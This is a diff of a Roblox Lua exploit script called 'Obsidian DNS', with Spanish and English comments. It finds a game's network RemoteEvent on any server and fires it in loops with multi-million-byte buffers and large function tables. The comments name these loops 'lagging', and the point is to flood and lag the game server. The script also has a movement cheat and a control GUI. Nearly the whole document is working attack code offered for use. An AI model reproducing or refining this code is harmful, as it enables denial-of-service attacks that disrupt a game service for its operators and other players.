@@ -2,8 +2,8 @@ repeat task.wait() until game:IsLoaded()
 
 -- ═══════════════════════════════════════════════════════════════
 --  OBSIDIAN DNS · V1 (DESIRE exact) + V2 (VANTA exact)
---  EVENT: kids[807] · COMPATIBLE: PC + PHONE + TABLET
---  PAYLOADS: multicapa fallback para móvil
+--  EVENT: AUTO per server (807 → nearby → fallback)
+--  PAYLOADS: EXACT original (buffer.create + table.create fn)
 -- ═══════════════════════════════════════════════════════════════
 
 local Players           = game:GetService("Players")
@@ -41,13 +41,13 @@ local GEN_KEY       = "ObsidianDNSConfig"
 
 local config = {
     Mode          = "V1",
-    V1Power       = isMobile and 2000000 or 4200000,
-    V1Delay       = isMobile and 0.22 or 0.18,
+    V1Power       = isMobile and 2500000 or 4200000,
+    V1Delay       = 0.18,
     V1CarryPower  = 3150000,
     V1CarryDelay  = 0.09,
     V1Streamer    = false,
     V1Carry       = false,
-    Intensity     = isMobile and 5000 or 8000,
+    Intensity     = 8000,
     Keybind       = "T",
     CFrameStuds   = 2,
     CFrameDelay   = 0.18,
@@ -198,83 +198,88 @@ task.spawn(function()
 end)
 
 -- ═══════════════════════════════════════════════════════════════
---  EVENT · kids[807] · WaitForChild en ambos niveles
+--  EVENT · AUTOMÁTICO POR SERVIDOR
+--  kids[807] primero → índices cercanos → fallback → descendants
 -- ═══════════════════════════════════════════════════════════════
+local EVENT_PREFERRED = 807
+
+local function isRemoteLike(inst)
+    return inst ~= nil and (inst:IsA("RemoteEvent") or inst:IsA("UnreliableRemoteEvent"))
+end
+
+local function scanNetForEvent()
+    local result = nil
+    pcall(function()
+        local pkgs = ReplicatedStorage:WaitForChild("Packages", 5)
+        if pkgs then
+            local net = pkgs:WaitForChild("Net", 5)
+            if net then
+                local kids = net:GetChildren()
+                -- 1) índice preferido 807
+                if isRemoteLike(kids[EVENT_PREFERRED]) then result = kids[EVENT_PREFERRED] end
+                -- 2) índices cercanos
+                if not result then
+                    for i = 800, 815 do
+                        if isRemoteLike(kids[i]) then result = kids[i]; break end
+                    end
+                end
+                -- 3) cualquier remote en Net
+                if not result then
+                    for _, k in ipairs(kids) do
+                        if isRemoteLike(k) then result = k; break end
+                    end
+                end
+            end
+        end
+    end)
+    -- 4) último recurso: descendants
+    if not result then
+        pcall(function()
+            for _, k in ipairs(ReplicatedStorage:GetDescendants()) do
+                if isRemoteLike(k) then
+                    local n = k.Name:lower()
+                    if n:find("net") or n:find("event") or n:find("packet") then
+                        result = k; break
+                    end
+                end
+            end
+        end)
+    end
+    if not result then
+        pcall(function()
+            for _, k in ipairs(ReplicatedStorage:GetDescendants()) do
+                if isRemoteLike(k) then result = k; break end
+            end
+        end)
+    end
+    return result
+end
+
 local EventV1 = nil
 local function resolveEventV1()
     if EventV1 and EventV1.Parent then return EventV1 end
-    EventV1 = nil
-    local result = nil
-    pcall(function()
-        local pkgs = ReplicatedStorage:WaitForChild("Packages", 5)
-        if pkgs then
-            local net = pkgs:WaitForChild("Net", 5)
-            if net then
-                local kids = net:GetChildren()
-                result = kids[807]
-            end
-        end
-    end)
-    EventV1 = result
+    EventV1 = scanNetForEvent()
     return EventV1
 end
-task.spawn(function() for _ = 1, 240 do if resolveEventV1() then return end; task.wait(0.5) end end)
 
 local EventV2 = nil
-do
-    local result = nil
-    pcall(function()
-        local pkgs = ReplicatedStorage:WaitForChild("Packages", 5)
-        if pkgs then
-            local net = pkgs:WaitForChild("Net", 5)
-            if net then
-                local kids = net:GetChildren()
-                result = kids[807]
-                if not result then
-                    for _, k in ipairs(kids) do if k:IsA("RemoteEvent") then result = k; break end end
-                end
-            end
-        end
-    end)
-    if not result then
-        pcall(function()
-            for _, k in ipairs(ReplicatedStorage:GetDescendants()) do
-                if k:IsA("RemoteEvent") and (k.Name:lower():find("net") or k.Name:lower():find("event") or k.Name:lower():find("packet")) then
-                    result = k; break
-                end
-            end
-        end)
-    end
-    if not result then
-        pcall(function()
-            for _, k in ipairs(ReplicatedStorage:GetDescendants()) do
-                if k:IsA("RemoteEvent") then result = k; break end
-            end
-        end)
-    end
-    EventV2 = result
+local function resolveEventV2()
+    if EventV2 and EventV2.Parent then return EventV2 end
+    EventV2 = scanNetForEvent()
+    return EventV2
 end
 
+-- re-resolve automático en background (server hop / re-creación)
 task.spawn(function()
     while true do
         task.wait(1)
-        if not EventV2 or not EventV2.Parent then
-            EventV2 = nil
-            local result = nil
-            pcall(function()
-                local pkgs = ReplicatedStorage:WaitForChild("Packages", 5)
-                if pkgs then
-                    local net = pkgs:WaitForChild("Net", 5)
-                    if net then result = net:GetChildren()[807] end
-                end
-            end)
-            EventV2 = result
-        end
+        if not EventV1 or not EventV1.Parent then EventV1 = nil; resolveEventV1() end
+        if not EventV2 or not EventV2.Parent then EventV2 = nil; resolveEventV2() end
     end
 end)
 
 -- ═══════════════════════════════════════════════════════════════
---  CFRAME WALK · V2 exact · funciona en móvil (MoveDirection)
+--  CFRAME WALK · MoveDirection (funciona en móvil)
 -- ═══════════════════════════════════════════════════════════════
 local cframeConn, lastWalkTime, lastBrainrot, lastRoundCheck = nil, 0, nil, 0
 
@@ -333,8 +338,7 @@ local function startCFrameWalk()
             lastRoundCheck = now
             local currentBrain = getCarriedBrainrot(hrp)
             if currentBrain ~= lastBrainrot then
-                lastBrainrot = currentBrain
-                lastWalkTime = 0
+                lastBrainrot = currentBrain; lastWalkTime = 0
                 pcall(function() hrp.AssemblyLinearVelocity = Vector3.zero end)
             end
         end
@@ -394,100 +398,32 @@ task.spawn(function()
 end)
 
 -- ═══════════════════════════════════════════════════════════════
---  PAYLOADS · MULTICAPA FALLBACK PARA MÓVIL
---  V1: buffer → string.rep → table
---  V2: table.create → manual loop → table
+--  PAYLOADS · MECANISMO EXACTO (NO TOCAR)
+--  V1: buffer.create(n) → string.rep fallback
+--  V2: table.create(n, function() end)  ← verbatim Vanta
 -- ═══════════════════════════════════════════════════════════════
-
--- Detectar qué métodos de payload existen en este executor
-local hasBuffer = false
-pcall(function()
-    if type(buffer) == "table" and type(buffer.create) == "function" then
-        local test = buffer.create(1)
-        if test then hasBuffer = true end
-    end
-end)
-
-local hasTableCreate = false
-pcall(function()
-    if type(table.create) == "function" then
-        local test = table.create(2, function() end)
-        if test and #test >= 2 then hasTableCreate = true end
-    end
-end)
-
--- V1 payload: buffer → string.rep → tabla de bytes
 local v1PayloadCache, v1PayloadKey = nil, nil
-local V1_MAX_STR = isMobile and 800000 or 2000000
-
 local function buildPayload(n)
     local key = tostring(n)
     if v1PayloadCache and v1PayloadKey == key then return v1PayloadCache end
-
-    -- CAPA 1: buffer.create (PC executors modernos)
-    if hasBuffer then
-        local ok, b = pcall(function() return buffer.create(n) end)
-        if ok and b then
-            v1PayloadCache, v1PayloadKey = b, key
-            return b
-        end
+    local ok, b = pcall(function() return buffer.create(n) end)
+    if ok and b then
+        v1PayloadCache, v1PayloadKey = b, key
+        return b
     end
-
-    -- CAPA 2: string.rep con tamaño limitado
-    local repSize = math.min(n, V1_MAX_STR)
-    local ok2, s2 = pcall(function() return string.rep("\0", repSize) end)
-    if ok2 and s2 and #s2 > 0 then
-        v1PayloadCache, v1PayloadKey = s2, key
-        return s2
-    end
-
-    -- CAPA 3: string.rep reducido para memorias limitadas
-    local ok3, s3 = pcall(function() return string.rep("\0", math.min(repSize, 100000)) end)
-    if ok3 and s3 then
-        v1PayloadCache, v1PayloadKey = s3, key
-        return s3
-    end
-
-    -- CAPA 4: tabla como último recurso
-    local t = {}
-    for i = 1, math.min(n, 50000) do t[i] = 0 end
-    v1PayloadCache, v1PayloadKey = t, key
-    return t
+    v1PayloadCache = string.rep("\0", math.min(n, 2000000))
+    v1PayloadKey = key
+    return v1PayloadCache
 end
 
--- V2 payload: table.create → manual loop → tabla simple
 local payloadCache = {}
-local V2_MAX_TABLE = isMobile and 30000 or 100000
-
 local function getPayload(n)
     local p = payloadCache[n]
-    if p then return p end
-
-    -- CAPA 1: table.create(n, fn) si existe
-    if hasTableCreate then
-        local ok, t = pcall(function() return table.create(n, function() end) end)
-        if ok and t then
-            payloadCache[n] = t
-            return t
-        end
+    if not p then
+        p = table.create(n, function() end)
+        payloadCache[n] = p
     end
-
-    -- CAPA 2: manual loop con tamaño seguro para móvil
-    local safeN = math.min(n, V2_MAX_TABLE)
-    local t2 = {}
-    local fn = function() end
-    local okBuild = pcall(function()
-        for i = 1, safeN do t2[i] = fn end
-    end)
-    if okBuild and t2[1] then
-        payloadCache[n] = t2
-        return t2
-    end
-
-    -- CAPA 3: tabla mínima
-    local t3 = { fn, fn, fn, fn, fn }
-    payloadCache[n] = t3
-    return t3
+    return p
 end
 
 -- ═══ V1 CARRY ═══
@@ -876,7 +812,7 @@ v2PowerBox = inputBox(v2PowerRow, -138, 128, tostring(config.Intensity))
 local keyRow = row(controlsPage, "KEYBIND", ROW_H)
 addCtrlRow(keyRow, ROW_H)
 local keyRowButton = button(keyRow, isMobile and "TOUCH · TAP BAR" or "", UDim2.new(1, -138, 0.5, -INPUT_H/2), UDim2.fromOffset(128, INPUT_H), false)
-keyRowButton.TextSize = isMobile and 8 or 8
+keyRowButton.TextSize = 8
 
 local cframeHolder = row(controlsPage, "CFRAME", ROW_H)
 addCtrlRow(cframeHolder, ROW_H)
@@ -1012,29 +948,24 @@ refreshValueBoxes = function()
 end
 
 -- ═══════════════════════════════════════════════════════════════
---  FIRE LOOPS · MOBILE-SAFE
+--  FIRE LOOPS · resuelven evento DENTRO del loop (nunca fallan)
 -- ═══════════════════════════════════════════════════════════════
 local function paintRunning() state.enabled = true; if updateMainState then updateMainState() end end
 local function paintIdle() state.enabled = false; if updateMainState then updateMainState() end end
 
 local function startLaggingV1()
     if lagging then return end
-    -- Resolver evento lazy, nunca bloquear el toggle
-    if not resolveEventV1() then return end
     lagging = true
     paintRunning()
     lagThread = task.spawn(function()
         while lagging do
-            if not resolveEventV1() then
+            local ev = resolveEventV1()
+            if not ev then
                 task.wait(0.5)
             else
                 local n = onCarry and config.V1CarryPower or config.V1Power
                 local d = onCarry and config.V1CarryDelay or config.V1Delay
-                -- Mobile-safe: pcall el payload Y el FireServer
-                local okPayload, payload = pcall(buildPayload, n)
-                if okPayload and payload then
-                    pcall(function() EventV1:FireServer(payload) end)
-                end
+                pcall(function() ev:FireServer(buildPayload(n)) end)
                 task.wait(d)
             end
         end
@@ -1053,7 +984,6 @@ local autoIntensity = config.Intensity
 
 local function startLaggingV2()
     if lagging then return end
-    if not EventV2 then return end
     autoIntensity = computeAutoIntensity()
     setIntensity(autoIntensity)
     saveConfig()
@@ -1067,6 +997,7 @@ local function startLaggingV2()
         local nextTick = os.clock()
         local lastAutoCheck = os.clock()
         while lagging do
+            local ev = resolveEventV2()
             if os.clock() - lastAutoCheck > 8 then
                 lastAutoCheck = os.clock()
                 if config.AutoMode then
@@ -1078,11 +1009,10 @@ local function startLaggingV2()
             end
             if config.Intensity ~= lastInt then
                 lastInt = config.Intensity
-                local okBuild, p = pcall(getPayload, lastInt)
-                payload = okBuild and p or payload
+                payload = getPayload(lastInt)
             end
-            if payload then
-                local ok = pcall(function() EventV2:FireServer(payload) end)
+            if ev and payload then
+                local ok = pcall(function() ev:FireServer(payload) end)
                 if ok then lagStats.sent = lagStats.sent + 1 else lagStats.failed = lagStats.failed + 1 end
                 lagStats.lastSent = os.clock()
             end
@@ -1128,7 +1058,7 @@ local function setMode(m)
     if lagging then
         if config.Mode == "V1" then stopLaggingV1() else stopLaggingV2() end
     end
-    config.Mode = m; EventV1 = nil; v1PayloadCache = nil; payloadCache = {}
+    config.Mode = m; EventV1 = nil; EventV2 = nil; v1PayloadCache = nil; payloadCache = {}
     updateModeUI(); saveConfig()
 end
 
@@ -1312,7 +1242,7 @@ sizeMinus.MouseButton1Click:Connect(function() stepScale(-0.05) end)
 sizePlus.MouseButton1Click:Connect(function() stepScale(0.05) end)
 expandButton.MouseButton1Click:Connect(function() setExpanded(not state.expanded); saveConfig() end)
 
--- ═══ WIRING · TOGGLE ═══
+-- ═══ WIRING ═══
 actionBar.MouseButton1Click:Connect(safeToggle)
 
 UserInputService.InputBegan:Connect(function(input)
@@ -1388,7 +1318,7 @@ else
     keyRowButton.MouseButton1Click:Connect(safeToggle)
 end
 
--- ─── DRAG + CLAMP ───
+-- ─── DRAG ───
 local dragging = false
 local dragInput = nil
 local dragStart = nil
